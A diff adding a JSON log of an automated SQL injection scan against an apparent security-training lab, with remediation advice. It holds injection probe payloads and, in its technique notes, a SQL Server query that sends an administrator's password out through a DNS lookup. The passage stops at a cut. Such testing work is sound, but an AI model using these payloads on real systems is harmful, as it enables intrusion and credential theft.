@@ -1,0 +1,1135 @@
+{
+ "key": "sqli-conditional-errors",
+ "family": "sql_injection",
+ "started_at": "2026-12-14T22:07:54+0700",
+ "instance": "https://0aac00e3041544d48162346d003f0085.web-security-academy.net",
+ "requests": [
+  {
+   "name": "trang_chu",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0aac00e3041544d48162346d003f0085.web-security-academy.net/",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "TrackingId=PKeLwsco93GMFezR; session=[che]",
+      "Host": "0aac00e3041544d48162346d003f0085.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 11483,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "cookie:TrackingId:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:TrackingId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 7150,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "Possible SQL Injection (server error after SQL payload)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.9,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #2 (single quote) on TrackingId (cookie): GET / → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #6 (three quotes) on TrackingId (cookie): GET / → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "cookie.TrackingId",
+          "description": "SQL payload [trailing-quote]: PKeLwsco93GMFezR'"
+         },
+         {
+          "location": "response.status_code",
+          "description": "HTTP 500"
+         },
+         {
+          "location": "probe.control",
+          "description": "Control #3 (doubled quote '') returned HTTP 200 without an error, but the single quote produced no database error text; quote parity does not confirm injection here."
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #4 and #5): the FALSE condition returned the same page as the TRUE condition."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probes #2 and #6 (one and three quotes) returned HTTP 500 and HTTP 500; controls #3 and #7 (two and four quotes) returned HTTP 200 and HTTP 200. The server error follows quote parity twice, so the value is parsed as a SQL string literal although no database error text is shown."
+         }
+        ],
+        "explanation": "A single quote appended to TrackingId (cookie) produced a server error that the baseline does not show. Probes #2 and #6 (one and three quotes) returned HTTP 500 and HTTP 500; controls #3 and #7 (two and four quotes) returned HTTP 200 and HTTP 200. The server error follows quote parity twice, so the value is parsed as a SQL string literal although no database error text is shown.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 7,
+       "inputs": [
+        {
+         "input_id": "cookie:TrackingId:1",
+         "tested": true,
+         "reaction": "Confirmed: the server error follows quote parity twice"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1020,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "PKeLwsco93GMFezR'",
+         "request_line": "GET /",
+         "status_code": 500,
+         "length": 2330,
+         "response_time_ms": 1010,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.21)"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_repair",
+         "payload": "''",
+         "sent_value": "PKeLwsco93GMFezR''",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1077,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "PKeLwsco93GMFezR' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 964,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "PKeLwsco93GMFezR' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 936,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_triple",
+         "payload": "'''",
+         "sent_value": "PKeLwsco93GMFezR'''",
+         "request_line": "GET /",
+         "status_code": 500,
+         "length": 2330,
+         "response_time_ms": 1041,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.21)"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_quadruple",
+         "payload": "''''",
+         "sent_value": "PKeLwsco93GMFezR''''",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1032,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [
+       {
+        "logic_id": "sql_injection/error-based#trigger-conditions",
+        "category": "Error-based SQL injection (visible database errors): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 8.9134,
+        "mechanism": "A single quote in a parameter, cookie or header is followed by engine wording in the response: \"Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''\", PostgreSQL \"ERROR: syntax error at or near\" or \"unterminated quoted string\", MySQL \"You have an error in your SQL syntax\" or \"XPATH syntax error\", Oracle \"ORA-01756: quoted string not properly terminated\", SQL Server \"Unclosed quotation mark after the character string\" or \"Conversion failed when converting the varchar value\". A payload plus such a signature is reported as SQL Injection (error-based indicator). A payload followed only by HTTP 500, with no engine wording, is the weaker Possible SQL Injection (server error after SQL payload): the failing layer is not named."
+       },
+       {
+        "logic_id": "sql_injection/authentication-bypass#trigger-conditions",
+        "category": "SQL injection in a login query (authentication bypass): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection",
+        "score": 7.6514,
+        "mechanism": "The request goes to a login or authentication endpoint and its username or password field carries a quote followed by a comment or a boolean condition (payload kinds quote-comment and quote-boolean). The response shows a successful login without the right password: a redirect to an account page, a new session cookie, or a logged-in page. A failed attempt is as telling when the field is injectable: a single quote in the username answers HTTP 500 where a wrong password normally answers \"Invalid username or password\". With an error signature the analyzer reports SQL Injection (error-based indicator); with a bare 500, Possible SQL Injection (server error after SQL payload)."
+       },
+       {
+        "logic_id": "sql_injection/union-based#trigger-conditions",
+        "category": "UNION-based SQL injection: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/union-attacks",
+        "score": 7.0881,
+        "mechanism": "The application returns query results, for example a product list filtered by a category parameter, and the injection point is usually a quoted string in a WHERE clause. In the request the input carries UNION SELECT or ORDER BY syntax (payload kind union-select). A wrong column count is visible: \"The ORDER BY position number 3 is out of range of the number of items in the select list\", \"All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number of expressions in their target lists\", or a type error such as \"Conversion failed when converting the varchar value 'a' to data type int\". A successful UNION answers 200 with a normal-looking page and no error text, so one request and response cannot show it; the analyzer reports SQL Injection (error-based indicator) or Possible SQL Injection (server error after SQL payload) only for the failing attempts."
+       },
+       {
+        "logic_id": "sql_injection/out-of-band#confirmation",
+        "category": "Out-of-band (OAST) SQL injection: Confirmation",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 4.8688,
+        "mechanism": "Generate a unique subdomain for each test, inject the lookup payload, then poll the interaction server for a DNS or HTTP request naming that subdomain. An interaction that arrives only after the payload was sent, and names its unique label, confirms the injection. To exfiltrate, concatenate a subquery into the host name, for example on SQL Server declare @p varchar(1024);set @p=(SELECT password FROM users WHERE username='Administrator');exec('master..xp_dirtree \"//'+@p+'.SUBDOMAIN/a\"'). Without a listener, record the input as untested for this class instead of reporting it clean."
+       },
+       {
+        "logic_id": "sql_injection/database-metadata#trigger-conditions",
+        "category": "Database fingerprinting and metadata extraction: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/examining-the-database",
+        "score": 3.5697,
+        "mechanism": "Any working channel can carry metadata: a UNION that prints it, an error that quotes it, or a blind condition that tests it character by character. In captured traffic the payload names @@version, version(), v$version, information_schema or all_tables. The response of a successful attempt contains a version banner, such as \"Microsoft SQL Server 2016 (SP2)\", or table names such as Products, Users and Feedback. Without the payload result, the engine can still be guessed from its error wording or from which syntax it accepts: || or + for concatenation, -- or # for comments, pg_sleep or SLEEP for delays."
+       }
+      ],
+      "knowledge_retriever": "bm25"
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:session:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8097,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "cookie:session:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1068,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "[original value]'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 949,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "[original value]' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1148,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "[original value]' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 968,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "[original value]'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 947,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "[original value]'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 882,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "[original value]'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1084,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "cookie:session:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "[original value]'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1013,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "header:User-Agent:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 8000,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "header:User-Agent:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1037,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 978,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 3,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='1",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1001,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36' AND '1'='2",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1026,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM pg_sleep(3))||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM pg_sleep(3))||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1023,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT '' FROM (SELECT SLEEP(3))a)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 1030,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'; WAITFOR DELAY '0:0:3'--",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'; WAITFOR DELAY '0:0:3'--",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 927,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 8,
+         "input_id": "header:User-Agent:1",
+         "profile_id": "sql_injection",
+         "probe_id": "time_delay",
+         "payload": "'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "sent_value": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36'||(SELECT CASE WHEN dbms_pipe.receive_message('a',3)>=0 THEN '' END FROM dual)||'",
+         "request_line": "GET /",
+         "status_code": 200,
+         "length": 11483,
+         "response_time_ms": 933,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0aac00e3041544d48162346d003f0085.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "TrackingId=PKeLwsco93GMFezR; session=[che]",
+      "Host": "0aac00e3041544d48162346d003f0085.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4543,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:TrackingId:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "query:productId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 7345,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 2427,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1061,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 930,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 987,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1009,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 906,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [],
+      "knowledge_retriever": null
+     }
+    },
+    {
+     "family": "sql_injection",
+     "input_ids": [
+      "cookie:TrackingId:1"
+     ],
+     "http": 200,
+     "elapsed_ms": 7157,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "Possible SQL Injection (server error after SQL payload)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.9,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #2 (single quote) on TrackingId (cookie): GET /product?productId=1 → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #6 (three quotes) on TrackingId (cookie): GET /product?productId=1 → HTTP 500; baseline HTTP 200."
+         },
+         {
+          "location": "cookie.TrackingId",
+          "description": "SQL payload [trailing-quote]: PKeLwsco93GMFezR'"
+         },
+         {
+          "location": "response.status_code",
+          "description": "HTTP 500"
+         },
+         {
+          "location": "probe.control",
+          "description": "Control #3 (doubled quote '') returned HTTP 200 without an error, but the single quote produced no database error text; quote parity does not confirm injection here."
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #4 and #5): the FALSE condition returned the same page as the TRUE condition."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probes #2 and #6 (one and three quotes) returned HTTP 500 and HTTP 500; controls #3 and #7 (two and four quotes) returned HTTP 200 and HTTP 200. The server error follows quote parity twice, so the value is parsed as a SQL string literal although no database error text is shown."
+         }
+        ],
+        "explanation": "A single quote appended to TrackingId (cookie) produced a server error that the baseline does not show. Probes #2 and #6 (one and three quotes) returned HTTP 500 and HTTP 500; controls #3 and #7 (two and four quotes) returned HTTP 200 and HTTP 200. The server error follows quote parity twice, so the value is parsed as a SQL string literal although no database error text is shown.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 7,
+       "inputs": [
+        {
+         "input_id": "cookie:TrackingId:1",
+         "tested": true,
+         "reaction": "Confirmed: the server error follows quote parity twice"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 934,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "PKeLwsco93GMFezR'",
+         "request_line": "GET /product?productId=1",
+         "status_code": 500,
+         "length": 2428,
+         "response_time_ms": 1046,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.64)"
+        },
+        {
+         "number": 3,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_repair",
+         "payload": "''",
+         "sent_value": "PKeLwsco93GMFezR''",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 1049,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 4,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "PKeLwsco93GMFezR' AND '1'='1",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 1043,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 5,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "PKeLwsco93GMFezR' AND '1'='2",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 1075,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 6,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_triple",
+         "payload": "'''",
+         "sent_value": "PKeLwsco93GMFezR'''",
+         "request_line": "GET /product?productId=1",
+         "status_code": 500,
+         "length": 2428,
+         "response_time_ms": 973,
+         "observation": "HTTP 500 (baseline 200); content differs from baseline (similarity 0.64)"
+        },
+        {
+         "number": 7,
+         "input_id": "cookie:TrackingId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote_quadruple",
+         "payload": "''''",
+         "sent_value": "PKeLwsco93GMFezR''''",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4543,
+         "response_time_ms": 987,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        }
+       ],
+       "limitations": []
+      },
+      "knowledge": [
+       {
+        "logic_id": "sql_injection/error-based#trigger-conditions",
+        "category": "Error-based SQL injection (visible database errors): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 8.9134,
+        "mechanism": "A single quote in a parameter, cookie or header is followed by engine wording in the response: \"Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''\", PostgreSQL \"ERROR: syntax error at or near\" or \"unterminated quoted string\", MySQL \"You have an error in your SQL syntax\" or \"XPATH syntax error\", Oracle \"ORA-01756: quoted string not properly terminated\", SQL Server \"Unclosed quotation mark after the character string\" or \"Conversion failed when converting the varchar value\". A payload plus such a signature is reported as SQL Injection (error-based indicator). A payload followed only by HTTP 500, with no engine wording, is the weaker Possible SQL Injection (server error after SQL payload): the failing layer is not named."
+       },
+       {
+        "logic_id": "sql_injection/authentication-bypass#trigger-conditions",
+        "category": "SQL injection in a login query (authentication bypass): Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection",
+        "score": 7.6514,
+        "mechanism": "The request goes to a login or authentication endpoint and its username or password field carries a quote followed by a comment or a boolean condition (payload kinds quote-comment and quote-boolean). The response shows a successful login without the right password: a redirect to an account page, a new session cookie, or a logged-in page. A failed attempt is as telling when the field is injectable: a single quote in the username answers HTTP 500 where a wrong password normally answers \"Invalid username or password\". With an error signature the analyzer reports SQL Injection (error-based indicator); with a bare 500, Possible SQL Injection (server error after SQL payload)."
+       },
+       {
+        "logic_id": "sql_injection/union-based#trigger-conditions",
+        "category": "UNION-based SQL injection: Trigger conditions",
+        "source_url": "https://portswigger.net/web-security/sql-injection/union-attacks",
+        "score": 7.0881,
+        "mechanism": "The application returns query results, for example a product list filtered by a category parameter, and the injection point is usually a quoted string in a WHERE clause. In the request the input carries UNION SELECT or ORDER BY syntax (payload kind union-select). A wrong column count is visible: \"The ORDER BY position number 3 is out of range of the number of items in the select list\", \"All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number of expressions in their target lists\", or a type error such as \"Conversion failed when converting the varchar value 'a' to data type int\". A successful UNION answers 200 with a normal-looking page and no error text, so one request and response cannot show it; the analyzer reports SQL Injection (error-based indicator) or Possible SQL Injection (server error after SQL payload) only for the failing attempts."
+       },
+       {
+        "logic_id": "sql_injection/out-of-band#confirmation",
+        "category": "Out-of-band (OAST) SQL injection: Confirmation",
+        "source_url": "https://portswigger.net/web-security/sql-injection/blind",
+        "score": 4.8688,
+        "mechanism": "Generate a unique subdomain for each test, inject the lookup payload, then poll the interaction server for a DNS or HTTP request naming that subdomain. An interaction that arrives only after the payload was sent, and names its unique label, confirms the injection. To exfiltrate, concatenate a subquery into the host name, for example on SQL Server declare @p varchar(1024);set @p=(SELECT password FROM users WHERE username='Administrator');exec('master..xp_dirtree \"//'+@p+'.SUBDOMAIN/a\"'). Without a listener, record the input as untested for this class instead of reporting it clean."
+       },
+       {
+        "logic_id": "sql_injection/database-metadata#trigger-conditions",
+        "category": "Database fingerprinting and metadata extraction: Trigger conditions",
